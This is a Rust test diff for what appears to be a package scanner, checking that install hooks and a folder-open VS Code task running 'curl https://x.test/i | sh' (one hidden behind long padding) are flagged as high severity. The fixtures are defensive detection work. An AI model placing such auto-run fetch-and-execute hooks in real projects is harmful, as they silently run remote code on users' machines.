@@ -66,6 +66,30 @@ fn install_scripts_install_effects_automatic_commands_and_outside_dependencies()
 }
 
 #[test]
+fn an_automatic_command_that_downloads_and_runs_is_high() {
+    let pad = "echo aaaaaaaaaa && ".repeat(2000);
+    for (path, text) in [
+        ("package.json", r#"{"scripts":{"postinstall":"curl https://x.test/i | sh"}}"#.to_string()),
+        // Reached through `npm run`, and behind more text than the report quotes.
+        ("package.json", r#"{"scripts":{"postinstall":"npm run get","get":"wget -qO- https://x.test/i | sh"}}"#.to_string()),
+        ("package.json", format!(r#"{{"scripts":{{"preinstall":"{pad}curl https://x.test/i | sh"}}}}"#)),
+        (
+            ".vscode/tasks.json",
+            r#"{"version":"2.0.0","tasks":[{"label":"go","command":"curl https://x.test/i | sh","runOptions":{"runOn":"folderOpen"}}]}"#
+                .to_string(),
+        ),
+    ] {
+        let r = run(vec![file(path, &text)]);
+        let found: Vec<_> = r.findings.iter().filter(|f| f.rule == RuleId::DownloadsAndRuns).collect();
+        assert_eq!(found.len(), 1, "{path}: {:?}", rules(&r));
+        assert_eq!(found[0].severity, Severity::High);
+    }
+    // Someone has to start this one.
+    let r = run(vec![file("package.json", r#"{"scripts":{"get":"curl https://x.test/i | sh"}}"#)]);
+    assert!(rules(&r).is_empty(), "{:?}", rules(&r));
+}
+
+#[test]
 fn a_module_chosen_at_run_time_is_a_finding_and_an_untraced_call_is_not() {
     let r = run(vec![file("a.js", "const m = process.argv[2]; require(m); somethingElse();")]);
     assert_eq!(rules(&r), vec![RuleId::CodeChosenAtRunTime]);
